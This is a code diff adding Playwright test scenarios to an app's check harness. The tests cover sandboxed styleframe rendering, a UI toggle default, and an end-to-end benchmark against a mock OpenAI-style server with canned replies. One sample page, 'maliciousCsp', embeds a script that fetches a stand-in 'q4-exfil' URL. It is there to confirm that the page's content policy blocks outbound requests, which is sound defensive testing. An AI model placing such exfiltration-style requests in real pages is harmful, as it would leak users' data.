@@ -925,6 +925,213 @@ def run_all_checks(out_dir: Path | None = None) -> list[tuple[str, bool, str]]:
                 )
                 record("q2-accept-draft-no-cancel-race", ok_stop_race, f"{stop_race_res}")
 
+                # Scenario 17: Q4 static Styleframe isolated render matrix (SVG, HTML/CSS, Canvas 2D,
+                # Hybrid HTML+SVG+inline image, solid/blank rejection, malicious fetch CSP block).
+                sf_matrix_ext_reqs = []
+                def _on_sf_req(req):
+                    url = req.url
+                    if not url.startswith("http://127.0.0.1") and not url.startswith("http://localhost") and not url.startswith("data:") and not url.startswith("blob:") and not url.startswith("about:"):
+                        sf_matrix_ext_reqs.append(url)
+                page.on("request", _on_sf_req)
+                sf_matrix_res = page.evaluate(
+                    """async () => {
+                      const { renderStyleframeInSandbox } = await import('/src/features/motion/motionExporter.ts');
+                      const samples = {
+                        svgSubject: `<!doctype html><html><body style="margin:0;background:#F4F2EB"><svg viewBox="0 0 960 540" width="960" height="540"><rect x="120" y="100" width="380" height="320" rx="18" fill="#182A34"/><circle cx="310" cy="260" r="90" fill="#006B65"/><text x="560" y="220" font-size="36" fill="#182A34">Optical Module</text></svg></body></html>`,
+                        htmlLayout: `<!doctype html><html><body style="margin:0;background:#0F172A;color:#F8FAFC;font-family:sans-serif;display:flex;align-items:center;justify-content:space-between;padding:64px;box-sizing:border-box;width:960px;height:540px"><div style="width:45%;height:260px;background:linear-gradient(135deg,#0EA5E9,#6366F1);border-radius:20px"></div><div style="width:45%"><h1 style="font-size:42px;margin:0">Editorial Grid</h1><p style="font-size:20px;color:#CBD5E1">Structured visual hierarchy</p></div></body></html>`,
+                        canvas2d: `<!doctype html><html><body style="margin:0;background:#111827"><canvas id="c" width="960" height="540"></canvas><script>const ctx=document.getElementById('c').getContext('2d');ctx.fillStyle='#111827';ctx.fillRect(0,0,960,540);ctx.fillStyle='#F59E0B';ctx.fillRect(140,120,300,300);ctx.fillStyle='#10B981';ctx.beginPath();ctx.arc(680,270,120,0,Math.PI*2);ctx.fill();</script></body></html>`,
+                        hybridInline: `<!doctype html><html><body style="margin:0;background:#FAF8F5;position:relative;width:960px;height:540px;font-family:sans-serif"><svg viewBox="0 0 960 540" style="position:absolute;inset:0;width:100%;height:100%"><rect x="80" y="90" width="400" height="360" fill="#1E293B"/></svg><div style="position:absolute;right:80px;top:160px;color:#0F172A"><h2 style="font-size:34px;margin:0">Hybrid SVG+HTML</h2><img width="64" height="64" src="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSI2NCIgaGVpZ2h0PSI2NCI+PHJlY3Qgd2lkdGg9IjY0IiBoZWlnaHQ9IjY0IiBmaWxsPSIjZGY1NTMzIi8+PC9zdmc+" /></div></body></html>`,
+                        solidBlank: `<!doctype html><html><body style="margin:0;width:960px;height:540px;background:#F4F2EB"></body></html>`,
+                        maliciousCsp: `<!doctype html><html><head><meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self' 'unsafe-inline'; style-src 'self' 'unsafe-inline'; img-src 'self' data: blob:; connect-src 'none'"/></head><body style="margin:0;background:#111"><svg viewBox="0 0 960 540"><rect x="100" y="100" width="400" height="300" fill="#22C55E"/></svg><script>try{fetch('https://example.invalid/q4-exfil').catch(()=>{});}catch(e){}</script></body></html>`,
+                      };
+                      const out = {};
+                      for (const [k, html] of Object.entries(samples)) {
+                        const r = await renderStyleframeInSandbox({ html, width: 640, height: 360 });
+                        out[k] = {
+                          renderStatus: r.renderStatus,
+                          clientIsBlank: r.clientIsBlank,
+                          hasDataUrl: Boolean(r.dataUrl && r.dataUrl.startsWith('data:image/jpeg;base64,')),
+                          dataLen: r.dataUrl ? r.dataUrl.length : 0,
+                        };
+                      }
+                      out.remainingIframes = document.querySelectorAll('iframe').length;
+                      return out;
+                    }"""
+                )
+                page.remove_listener("request", _on_sf_req)
+                ok_sf_matrix = (
+                    sf_matrix_res["svgSubject"]["renderStatus"] == "rendered"
+                    and sf_matrix_res["svgSubject"]["hasDataUrl"]
+                    and sf_matrix_res["htmlLayout"]["renderStatus"] == "rendered"
+                    and sf_matrix_res["canvas2d"]["renderStatus"] == "rendered"
+                    and sf_matrix_res["hybridInline"]["renderStatus"] == "rendered"
+                    and sf_matrix_res["solidBlank"]["renderStatus"] == "blank_rejected"
+                    and sf_matrix_res["solidBlank"]["clientIsBlank"] is True
+                    and sf_matrix_res["maliciousCsp"]["renderStatus"] == "rendered"
+                    and len(sf_matrix_ext_reqs) == 0
+                    and sf_matrix_res["remainingIframes"] == 0
+                )
+                record("q4-styleframe-isolated-render-matrix", ok_sf_matrix, f"ext={sf_matrix_ext_reqs} res={sf_matrix_res}")
+
+                # Scenario 18: Q4 opt-in toggle defaults OFF in Motion Studio UI (preserving Static Compatibility).
+                motion_tab = page.locator('button:has-text("动效"), button:has-text("Motion")').first
+                if motion_tab.count() > 0:
+                    motion_tab.click()
+                    page.wait_for_selector('[data-testid="q4-creative-design-toggle"]', timeout=5000)
+                toggle_checked = page.evaluate(
+                    """() => {
+                      const el = document.querySelector('[data-testid="q4-creative-design-toggle"]');
+                      return el ? el.checked : null;
+                    }"""
+                )
+                ok_q4_ui = toggle_checked is False
+                record("q4-ui-opt-in-default-off", ok_q4_ui, f"toggle_checked={toggle_checked}")
+
+                # Scenario 19: Full Q4 Benchmark End-to-End with Mock OpenAI SSE + Real Go API + Real Chromium + FFmpeg
+                import http.server
+                import threading
+                import urllib.request
+
+                mock_call_count = {"n": 0}
+                q4_fused = json.dumps({
+                    "creativeBrief": {
+                        "schemaVersion": "1.0",
+                        "candidateId": "concept-a",
+                        "objective": "Explain optical hardware cutaway",
+                        "targetAudience": "tech viewers",
+                        "coreConcept": "Isometric layered cutaway",
+                        "visualMetaphor": "precision technical blueprint",
+                        "subjects": [{"name": "Optical Module", "structure": "4-layer isometric body", "keyParts": ["shell", "lens", "chip", "battery"], "appearanceAnchor": "warm paper + deep slate"}],
+                        "artDirection": {
+                            "visualGoal": "clean technical illustration",
+                            "palette": [{"role": "background", "hex": "#F4F2EB"}, {"role": "primary", "hex": "#182A34"}, {"role": "accent", "hex": "#006B65"}],
+                            "typography": {"primaryStyle": "sans", "scaleHierarchy": "title > label", "contrastRule": ">=4.5:1"},
+                            "materials": "matte paper",
+                        },
+                        "composition": {"safeMarginPercent": 7, "focalZone": "center-left", "textAndLabelZones": "right track", "hierarchy": ["subject", "title", "labels"]},
+                        "narrativeArc": {"opening": "establish", "development": "explode", "climax": "signal", "ending": "lockup"},
+                        "cameraAndRhythm": "smooth push",
+                        "keyFramesSpec": [{"sceneId": "s02", "targetTimeSec": 3.5, "purpose": "hero cutaway", "verifyFocus": "no overlap", "priority": 1}],
+                        "assetPlan": {"items": [{"id": "a1", "name": "Isometric SVG", "category": "procedural_supported", "role": "hero_subject", "sceneIds": ["s01", "s02"], "necessity": "required", "recommendedEngine": "gsap-svg", "feasibility": "supported", "fallbackStrategy": "SVG"}]},
+                        "avoid": ["text overlap"],
+                    },
+                    "spec": {
+                        "schemaVersion": "1.0",
+                        "title": "Optical Hardware Cutaway",
+                        "intent": {"type": "product-explainer", "objective": "Explain optical hardware"},
+                        "canvas": {"width": 1920, "height": 1080, "fps": 60, "duration": 8},
+                        "seed": 2026,
+                        "artDirection": {"concept": "Isometric cutaway", "palette": ["#F4F2EB", "#182A34", "#006B65"], "typography": "sans", "composition": "left subject right labels", "motionLanguage": "mechanical"},
+                        "scenes": [
+                            {"id": "s01", "start": 0, "end": 2, "purpose": "hook", "visual": "establish", "engine": "gsap-svg", "primitives": ["maskReveal"]},
+                            {"id": "s02", "start": 2, "end": 6, "purpose": "breakdown", "visual": "exploded layers", "engine": "gsap-svg", "primitives": ["explodeLayers"]},
+                            {"id": "s03", "start": 6, "end": 8, "purpose": "lockup", "visual": "reassemble", "engine": "gsap-svg", "primitives": ["cameraPush"]},
+                        ],
+                    },
+                }, ensure_ascii=False)
+                q4_sf_html = '<!doctype html><html><body style="margin:0;background:#F4F2EB"><svg viewBox="0 0 960 540" width="960" height="540"><rect x="120" y="100" width="380" height="320" rx="16" fill="#182A34"/><circle cx="310" cy="260" r="85" fill="#006B65"/><text x="580" y="230" font-size="34" fill="#182A34">Optical Lens</text></svg></body></html>'
+                q4_sf_crit = json.dumps({
+                    "passed": True, "summary": "Clean isometric composition.",
+                    "dimensions": {"subjectAccuracy": 88, "composition": 90, "typography": 86, "colorAndMaterial": 85, "hierarchy": 88, "promptAdherence": 92, "feasibility": 90},
+                    "defects": [], "extractedLayoutNotes": ["Subject left x=120..500", "Labels right x=580"],
+                })
+                q4_final_html = '<!doctype html><html><body style="margin:0;background:#F4F2EB"><svg viewBox="0 0 1920 1080" width="1920" height="1080"><rect id="r" x="240" y="200" width="760" height="640" rx="32" fill="#182A34"/><circle id="c" cx="620" cy="520" r="170" fill="#006B65"/><text x="1160" y="460" font-size="68" fill="#182A34">Optical Lens</text></svg><script>(function(){const DURATION=8;const tl=gsap.timeline({paused:true});tl.to("#r",{y:-60,duration:3},0.5).to("#c",{scale:1.15,transformOrigin:"center",duration:3},2.0).to("#r",{y:0,duration:2},5.5);window.CanvloomMotion.registerTimeline(tl,DURATION);})();</script></body></html>'
+                q4_final_crit = json.dumps({
+                    "scoreScale": "0-100", "passed": True, "summary": "Consistent with Styleframe.",
+                    "dimensions": {"visualBeauty": 87, "creativity": 85, "motion": 86, "visualDetail": 85, "rhythm": 84, "intent": 90, "consistency": 88},
+                    "defects": [], "reviewLimitations": ["static frames"],
+                })
+
+                class _Q4MockHandler(http.server.BaseHTTPRequestHandler):
+                    def log_message(self, format, *args):
+                        return
+                    def do_POST(self):
+                        length = int(self.headers.get("Content-Length", "0"))
+                        _ = self.rfile.read(length)
+                        mock_call_count["n"] += 1
+                        idx = mock_call_count["n"]
+                        text = [q4_fused, q4_sf_html, q4_sf_crit, q4_final_html, q4_final_crit][min(idx - 1, 4)]
+                        chunk = json.dumps({
+                            "id": f"chatcmpl-q4-e2e-{idx}",
+                            "model": "gpt-6.2-sol",
+                            "choices": [{"index": 0, "delta": {"role": "assistant", "content": text}, "finish_reason": "stop"}],
+                            "usage": {"prompt_tokens": 500, "completion_tokens": 400, "total_tokens": 900},
+                        })
+                        body = f"data: {chunk}\n\ndata: [DONE]\n\n".encode("utf-8")
+                        self.send_response(200)
+                        self.send_header("Content-Type", "text/event-stream")
+                        self.send_header("Content-Length", str(len(body)))
+                        self.end_headers()
+                        self.wfile.write(body)
+
+                mock_srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), _Q4MockHandler)
+                mock_port = mock_srv.server_address[1]
+                mock_thread = threading.Thread(target=mock_srv.serve_forever, daemon=True)
+                mock_thread.start()
+                try:
+                    # Register mock provider against real Go backend
+                    prov_req = urllib.request.Request(
+                        f"http://127.0.0.1:{backend_port}/api/v1/providers",
+                        data=json.dumps({
+                            "name": "Q4 Bench Mock",
+                            "baseUrl": f"http://127.0.0.1:{mock_port}",
+                            "apiKey": "sk-mock-q4-e2e",
+                            "channels": [{"protocolType": "openai.chat", "baseUrlMode": "root", "extraConfig": {"allowPrivateNetwork": True}}],
+                        }).encode("utf-8"),
+                        headers={"Content-Type": "application/json"},
+                        method="POST",
+                    )
+                    with urllib.request.urlopen(prov_req, timeout=10) as pr:
+                        prov_data = json.loads(pr.read().decode("utf-8"))
+                    with tempfile.TemporaryDirectory(prefix="canvloom-q4-bench-") as q4_tmp:
+                        q4_bench_out = Path(q4_tmp) / "q4-bench-e2e"
+                        bench_cmd = [
+                            sys.executable,
+                            str(ROOT / "scripts" / "motion_q0_benchmark.py"),
+                            "live",
+                            "--out", str(q4_bench_out),
+                            "--origin", f"http://127.0.0.1:{frontend_port}",
+                            "--api-base", f"http://127.0.0.1:{backend_port}",
+                            "--provider", prov_data["id"],
+                            "--channel", prov_data["channels"][0]["id"],
+                            "--approved-budget-usd", "5.0",
+                            "--mode", "standard",
+                            "--quality-loop",
+                            "--enable-creative-design",
+                            "--sample-ids", "B01-01",
+                            "--allow-runtime-drift",
+                        ]
+                        bench_proc = subprocess.run(bench_cmd, cwd=ROOT, capture_output=True, text=True, timeout=180)
+                        bench_report_path = q4_bench_out / "report.json"
+                        bench_rep = json.loads(bench_report_path.read_text(encoding="utf-8")) if bench_report_path.exists() else {}
+                        s0 = (bench_rep.get("samples") or [{}])[0]
+                        q4d = s0.get("q4Design") or {}
+                        sf0 = (q4d.get("styleframes") or [{}])[0]
+                        ql0 = s0.get("qualityLoop") or {}
+                        ok_q4_bench = (
+                            bench_proc.returncode == 0
+                            and (bench_rep.get("summary") or {}).get("movies") == 1
+                            and (s0.get("render") or {}).get("status") == "succeeded"
+                            and bool(((s0.get("render") or {}).get("video") or {}).get("sha256"))
+                            and bool(q4d.get("artDirectionHash"))
+                            and q4d.get("styleframeImagesAttached") == 1
+                            and sf0.get("renderStatus") == "rendered"
+                            and sf0.get("reviewStatus") == "passed"
+                            and bool((sf0.get("image") or {}).get("sha256"))
+                            and ql0.get("status") == "succeeded"
+                            and ql0.get("qualityLoopStatus") == "passed"
+                            and mock_call_count["n"] == 5
+                        )
+                        fail_detail = (s0.get("http") or {}).get("failureReason") or (s0.get("render") or {}).get("failureReason") or (s0.get("generation") or {}).get("errorSummary")
+                        record(
+                            "q4-benchmark-full-pipeline-e2e",
+                            ok_q4_bench,
+                            f"rc={bench_proc.returncode} calls={mock_call_count['n']} summary={bench_rep.get('summary')} sf={sf0.get('renderStatus')}/{sf0.get('reviewStatus')} attached={q4d.get('styleframeImagesAttached')} ql={ql0.get('status')}/{ql0.get('qualityLoopStatus')} fail={fail_detail} stderr={bench_proc.stderr.strip()[-200:] if bench_proc.stderr else ''}",
+                        )
+                finally:
+                    mock_srv.shutdown()
+                    mock_srv.server_close()
+
                 page.close()
                 browser.close()
         finally:
